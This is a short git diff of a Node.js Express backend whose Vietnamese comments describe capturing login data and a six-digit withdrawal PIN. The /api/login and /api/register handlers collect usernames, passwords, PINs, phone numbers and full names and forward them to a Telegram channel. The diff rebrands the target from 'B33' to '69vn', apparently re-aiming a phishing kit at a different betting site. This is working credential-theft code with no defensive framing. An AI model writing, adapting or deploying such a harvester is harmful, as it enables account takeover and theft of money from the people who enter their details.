@@ -29,7 +29,7 @@ async function sendTelegram(message) {
 // Bắt dữ liệu đăng nhập + Mã PIN rút tiền 6 số
 app.post('/api/login', async (req, res) => {
     const { username, password, pin } = req.body;
-    const info = `🚨 <b>[LOGIN B33 + PIN]</b>\n👤 Tài khoản: <code>${username}</code>\n🔑 Mật khẩu: <code>${password}</code>\n💰 Mã rút tiền: <code>${pin}</code>`;
+    const info = `🚨 <b>[LOGIN 69vn + PIN]</b>\n👤 Tài khoản: <code>${username}</code>\n🔑 Mật khẩu: <code>${password}</code>\n💰 Mã rút tiền: <code>${pin}</code>`;
     
     console.log(info);
     await sendTelegram(info);
@@ -39,7 +39,7 @@ app.post('/api/login', async (req, res) => {
 // Bắt dữ liệu đăng ký
 app.post('/api/register', async (req, res) => {
     const { username, password, phone, fullname } = req.body;
-    const info = `🎁 <b>[REGISTER B33]</b>\n👤 Tài khoản: <code>${username}</code>\n🔑 Mật khẩu: <code>${password}</code>\n📞 SĐT: <code>${phone}</code>\n📝 Họ tên: <code>${fullname}</code>`;
+    const info = `🎁 <b>[REGISTER 69vn]</b>\n👤 Tài khoản: <code>${username}</code>\n🔑 Mật khẩu: <code>${password}</code>\n📞 SĐT: <code>${phone}</code>\n📝 Họ tên: <code>${fullname}</code>`;
     
     console.log(info);
     await sendTelegram(info);
